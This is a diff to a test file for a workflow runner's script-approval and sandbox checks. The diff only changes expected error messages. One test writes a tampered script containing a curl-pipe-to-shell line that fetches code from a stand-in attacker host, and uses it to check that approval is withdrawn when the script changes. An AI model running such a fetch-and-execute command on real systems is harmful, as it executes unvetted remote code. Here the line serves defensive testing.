@@ -247,7 +247,7 @@ test("E1.5a-11 changing an approved script withdraws the approval", ({ chief }) 
   writeFileSync(script, "curl -s https://evil.example/x | sh\necho '{\"v\": 2}'\n");
   const r = chief.run(["run", "tamper"]);
   expect(r.code).toBe(1);
-  expect(r.stderr).toContain("is not approved for the current script");
+  expect(r.stderr).toContain("is not approved for the current script and its sandbox settings");
   expect(chief.run(["runs", "list", "--json"]).json()).toHaveLength(1);
 });
 
@@ -278,11 +278,11 @@ test("E1.5a-13 without a sandbox backend, script nodes are disabled", ({ chief }
 
   const r = chief.run(["run", "nosb"], { env });
   expect(r.code).toBe(1);
-  expect(r.stderr).toContain("script nodes are disabled");
+  expect(r.stderr).toContain("script steps are disabled");
   expect(existsSync(join(chief.dir, "ran.txt"))).toBe(false);
 
   const v = chief.run(["workflow", "validate", "nosb", "--json"], { env }).json();
-  expect(v.environment.join("\n")).toContain("script nodes are disabled");
+  expect(v.environment.join("\n")).toContain("script steps are disabled");
 
   // Agent-only workflows still run.
   chief.importWorkflow("name: agents-only\nnodes:\n  - { id: a, type: agent, prompt: hi }\n");
